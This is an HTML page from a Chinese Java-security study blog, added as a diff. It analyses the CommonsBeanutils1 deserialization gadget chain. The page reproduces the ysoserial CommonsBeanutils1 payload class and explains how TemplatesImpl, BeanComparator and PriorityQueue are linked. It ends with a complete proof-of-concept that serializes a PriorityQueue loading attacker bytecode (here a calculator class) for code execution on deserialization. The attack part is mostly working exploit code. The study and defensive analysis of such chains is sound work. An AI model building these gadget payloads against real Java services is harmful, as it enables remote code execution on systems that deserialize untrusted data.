@@ -1,0 +1,334 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>cb1 · 月笔记</title>
+<meta name="description" content="建议自己跟着yso的链子走一遍调用流程 依赖 jdk8即可 下载commons-beanutils源码 yso cb1利用链 commns BeanUtils简介 CommonsBeanUtils是一个操作JavaBean的工具类 JavaBean就是一个实体类的getter setter方法 我们可以通过CommonsBeanUtils…">
+<meta property="og:title" content="cb1 · 月笔记">
+<meta property="og:description" content="建议自己跟着yso的链子走一遍调用流程 依赖 jdk8即可 下载commons-beanutils源码 yso cb1利用链 commns BeanUtils简介 CommonsBeanUtils是一个操作JavaBean的工具类 JavaBean就是一个实体类的getter setter方法 我们可以通过CommonsBeanUtils…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/tk2wplf2dzc01m3c.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/tk2wplf2dzc01m3c.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=漏洞研究">漏洞研究</a>
+      <span>/</span><span class="crumb-current">漏洞研究 / 组件 / cb链</span>
+    </nav>
+    <h1>cb1</h1>
+    <div class="article-meta">
+      <span>2026-09-03</span><span class="dot">·</span>
+      <span>7323 字</span><span class="dot">·</span>
+      <span>约 16 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/tk2wplf2dzc01m3c" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<p>建议自己跟着yso的链子走一遍调用流程</p>
+<h1 id="依赖">依赖<a class="anchor" href="#依赖" aria-hidden="true">#</a></h1>
+<p>jdk8即可</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">&lt;dependency&gt;  
+ &lt;groupId&gt;commons-beanutils&lt;/groupId&gt;  
+ &lt;artifactId&gt;commons-beanutils&lt;/artifactId&gt;  
+ &lt;version&gt;1.9.2&lt;/version&gt;  
+&lt;/dependency&gt;  
+&lt;!-- https://mvnrepository.com/artifact/commons-collections/commons-collections --&gt;  
+&lt;dependency&gt;  
+ &lt;groupId&gt;commons-collections&lt;/groupId&gt;  
+ &lt;artifactId&gt;commons-collections&lt;/artifactId&gt;  
+ &lt;version&gt;3.1&lt;/version&gt;  
+&lt;/dependency&gt;  
+&lt;!-- https://mvnrepository.com/artifact/commons-logging/commons-logging --&gt;  
+&lt;dependency&gt;  
+ &lt;groupId&gt;commons-logging&lt;/groupId&gt;  
+ &lt;artifactId&gt;commons-logging&lt;/artifactId&gt;  
+ &lt;version&gt;1.2&lt;/version&gt;  
+&lt;/dependency&gt;</code></pre></figure>
+<p><strong>下载commons-beanutils源码</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">mvn dependency:sources -DincludeArtifactIds=commons-beanutils</code></pre></figure>
+<h1 id="yso-cb1利用链">yso cb1利用链<a class="anchor" href="#yso-cb1利用链" aria-hidden="true">#</a></h1>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package ysoserial.payloads;
+
+import java.math.BigInteger;
+import java.util.PriorityQueue;
+
+import org.apache.commons.beanutils.BeanComparator;
+
+import ysoserial.payloads.annotation.Authors;
+import ysoserial.payloads.annotation.Dependencies;
+import ysoserial.payloads.util.Gadgets;
+import ysoserial.payloads.util.PayloadRunner;
+import ysoserial.payloads.util.Reflections;
+
+@SuppressWarnings({ &quot;rawtypes&quot;, &quot;unchecked&quot; })
+@Dependencies({&quot;commons-beanutils:commons-beanutils:1.9.2&quot;, &quot;commons-collections:commons-collections:3.1&quot;, &quot;commons-logging:commons-logging:1.2&quot;})
+@Authors({ Authors.FROHOFF })
+public class CommonsBeanutils1 implements ObjectPayload&lt;Object&gt; {
+
+	public Object getObject(final String command) throws Exception {
+		final Object templates = Gadgets.createTemplatesImpl(command);
+		// mock method name until armed
+		final BeanComparator comparator = new BeanComparator(&quot;lowestSetBit&quot;);
+
+		// create queue with numbers and basic comparator
+		final PriorityQueue&lt;Object&gt; queue = new PriorityQueue&lt;Object&gt;(2, comparator);
+		// stub data for replacement later
+		queue.add(new BigInteger(&quot;1&quot;));
+		queue.add(new BigInteger(&quot;1&quot;));
+
+		// switch method called by comparator
+		Reflections.setFieldValue(comparator, &quot;property&quot;, &quot;outputProperties&quot;);
+
+		// switch contents of queue
+		final Object[] queueArray = (Object[]) Reflections.getFieldValue(queue, &quot;queue&quot;);
+		queueArray[0] = templates;
+		queueArray[1] = templates;
+
+		return queue;
+	}
+
+	public static void main(final String[] args) throws Exception {
+		PayloadRunner.run(CommonsBeanutils1.class, args);
+	}
+}</code></pre></figure>
+<h1 id="commns-beanutils简介">commns BeanUtils简介<a class="anchor" href="#commns-beanutils简介" aria-hidden="true">#</a></h1>
+<p>CommonsBeanUtils是一个操作JavaBean的工具类</p>
+<p>JavaBean就是一个实体类的getter setter方法</p>
+<p>我们可以通过CommonsBeanUtils中的静态方法PropertyUtils.getProperty来直接调用任意JavaBean的getter方法</p>
+<p><strong>示例：</strong></p>
+<p><strong>标准JavaBean类</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun.deser.cb.cb1;
+
+public class JavaBeanTest {
+    private String name = &quot;test&quot;;
+
+    public String getName() {
+        return name;
+    }
+
+    public void setName(String name) {
+        this.name = name;
+    }
+}</code></pre></figure>
+<p><strong>测试类</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun.deser.cb.cb1;
+
+import org.apache.commons.beanutils.*;
+
+public class JavaBeanDemo {
+
+    public static void main(String[] args) throws Exception {
+        System.out.println(PropertyUtils.getProperty(new JavaBeanTest(),&quot;name&quot;));
+    }
+
+}</code></pre></figure>
+<p>getProperty会自动找到name属性对应的getter方法，然后执行返回name属性的值。我们可以通过这种方式达到任意方法执行</p>
+<h1 id="利用链分析">利用链分析<a class="anchor" href="#利用链分析" aria-hidden="true">#</a></h1>
+<h2 id="链尾">链尾<a class="anchor" href="#链尾" aria-hidden="true">#</a></h2>
+<p>链尾我们利用的是cc3中的利用方式，通过TemplatesImpl来动态加载类字节码</p>
+<p><strong>TemplatesImpl调用链</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">TemplatesImpl.getOutputProperties() 
+    -&gt; TemplatesImpl.newTransformer()
+        -&gt; TemplatesImpl.getTransletInstance()
+            -&gt; TemplatesImpl.defineTransletClasses()
+                -&gt; TransletClassLoader.defineClass()</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774766346166-64dca94b-3b88-41cd-b6b9-c2fd1f2084e4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>可以发现调用链开头的getOutputProperties()方法是个getter方法，并且是public修饰的方法，我们可以通过getProperty去调用它</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">public class Cb1Test {
+
+    public static void main(String[] args) throws Exception {
+
+        TemplatesImpl templates = new TemplatesImpl();
+        setValue(templates, &quot;_name&quot;, &quot;test&quot;);
+        setValue(templates, &quot;_tfactory&quot;, new TransformerFactoryImpl());
+        JavaClass calc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;calc&quot;).parse();
+        byte[][] byteCodes = {calc.getBytes()};
+        setValue(templates, &quot;_bytecodes&quot;, byteCodes);
+
+        PropertyUtils.getProperty(templates, &quot;outputProperties&quot;);
+
+    }
+
+    private static void setValue(Object obj, String fieldName, Object value) throws Exception {
+        Class&lt;?&gt; clazz = obj.getClass();
+        Field field = clazz.getDeclaredField(fieldName);
+        field.setAccessible(true);
+        field.set(obj, value);
+    }
+
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774766726863-ad09a96b-0f8a-44dd-acd9-17b647d7869d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>传入TemplatesImpl实例对象和属性名即可，属性名不需要带_，PropertyUtils会根据JavaBeans规范去寻找对应的getter方法</p>
+<h2 id="中间">中间<a class="anchor" href="#中间" aria-hidden="true">#</a></h2>
+<p>我继续寻找有谁调用了getProperty方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774768210993-3bae4115-cac2-4f14-bf50-51eb3845bff5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>发现BeanComparator.compare方法调用了getProperty，compare这个方法我们很熟悉，很多调用链中都用到了这个方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774768286484-6d553409-f154-49f7-82f1-36bd361e7249.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>继续寻找compare方法的调用</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774768431839-ac43239f-50c9-496f-acb2-e5fad98e5ee6.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>发现一个眼熟的类，PriorityQueue.siftDownUsingComparator()方法调用了compare()，很明显这是cc2的调用链</p>
+<p>接下来我们利用cc2来触发getProperty方法</p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">//        PropertyUtils.getProperty(templates, &quot;outputProperties&quot;);
+
+        BeanComparator&lt;Object&gt; beanComparator = new BeanComparator&lt;&gt;(&quot;outputProperties&quot;);
+        PriorityQueue&lt;Object&gt; priorityQueue = new PriorityQueue&lt;&gt;(beanComparator);
+        //设置queue数组中的第一个元素为无害元素，防止add时触发恶意执行
+        priorityQueue.add(&quot;1&quot;);
+        priorityQueue.add(templates);
+        setValue(priorityQueue, &quot;queue[1]&quot;, templates);
+
+        Method heapify = priorityQueue.getClass().getDeclaredMethod(&quot;heapify&quot;);
+        heapify.setAccessible(true);
+        heapify.invoke(priorityQueue);</code></pre></figure>
+<p>o1由<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;comparator.compare((E) c, (E) queue[right]) &gt; 0)&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;传入&lt;/font&gt;</p>
+<font style="color:#080808;background-color:#ffffff;">property由实例化时赋值</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774769319585-7d5a8bf3-a60f-4d50-9fc4-90b35d7397ce.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774770443203-7fabcb1c-a8e9-4827-a70f-ead438a9db5a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="链首">链首<a class="anchor" href="#链首" aria-hidden="true">#</a></h2>
+<p>链首的readObject和cc2也是一样，这里就不过多描述，直接放完整POC了</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774770536263-9a6b1e20-2f7b-49b3-9dc0-c6ad00707397.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun.deser.cb.cb1;
+
+import com.sun.org.apache.bcel.internal.classfile.ClassParser;
+import com.sun.org.apache.bcel.internal.classfile.JavaClass;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;
+import moon5.fun.Calc;
+import org.apache.commons.beanutils.BeanComparator;
+import org.apache.commons.beanutils.PropertyUtils;
+
+import java.lang.reflect.Field;
+import java.lang.reflect.Method;
+import java.util.PriorityQueue;
+import moon5.fun.ccTest;
+
+public class Cb1Test {
+
+    public static void main(String[] args) throws Exception {
+
+        TemplatesImpl templates = new TemplatesImpl();
+        setValue(templates, &quot;_name&quot;, &quot;test&quot;);
+        setValue(templates, &quot;_tfactory&quot;, new TransformerFactoryImpl());
+        JavaClass calc = new ClassParser(Calc.class.getResourceAsStream(&quot;Calc.class&quot;), &quot;calc&quot;).parse();
+        byte[][] byteCodes = {calc.getBytes()};
+        setValue(templates, &quot;_bytecodes&quot;, byteCodes);
+
+//        PropertyUtils.getProperty(templates, &quot;outputProperties&quot;);
+
+        BeanComparator&lt;Object&gt; beanComparator = new BeanComparator&lt;&gt;(&quot;outputProperties&quot;);
+        PriorityQueue&lt;Object&gt; priorityQueue = new PriorityQueue&lt;&gt;(beanComparator);
+        //设置queue数组中的第一个元素为无害元素，防止add时触发恶意执行
+        priorityQueue.add(&quot;1&quot;);
+        priorityQueue.add(templates);
+        setValue(priorityQueue, &quot;queue[1]&quot;, templates);
+
+        String payload = ccTest.serial(priorityQueue);
+        ccTest.unserial(payload);
+
+    }
+
+    private static void setValue(Object obj, String fieldName, Object value) throws Exception {
+        Class&lt;?&gt; clazz = obj.getClass();
+        Field field = clazz.getDeclaredField(fieldName);
+        field.setAccessible(true);
+        field.set(obj, value);
+    }
+
+}</code></pre></figure>
+<h1 id="流程分析">流程分析<a class="anchor" href="#流程分析" aria-hidden="true">#</a></h1>
+<p>cb1链和cc2和cc3差不多，链尾利用的是cc3的链尾，通过TemplatesImpl动态加载类字节码来进行命令执行</p>
+<p>中间通过BeanComparator.compare()方法来触发PropertyUtils.getProperty()去获取_outputProperties()对应的getter方法，进而触发链尾的逻辑</p>
+<p>链首和cc2是一样的，从PriorityQueue.readObject()到&lt;font style="color:#080808;background-color:#ffffff;"&gt;siftDownUsingComparator()会触发compare方法&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774790834635-e1d4ba2d-9955-4c97-87a1-ea300cbedd6b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="pmi6oqimy7xylwor.html"><span>← 更新一篇</span><b>RMI攻击方式</b></a><a class="pager-item next" href="cfet4g96poi3on47.html"><span>更早一篇 →</span><b>Log4j2复现</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#链尾">链尾</a></li><li class="toc-l2"><a href="#中间">中间</a></li><li class="toc-l2"><a href="#链首">链首</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
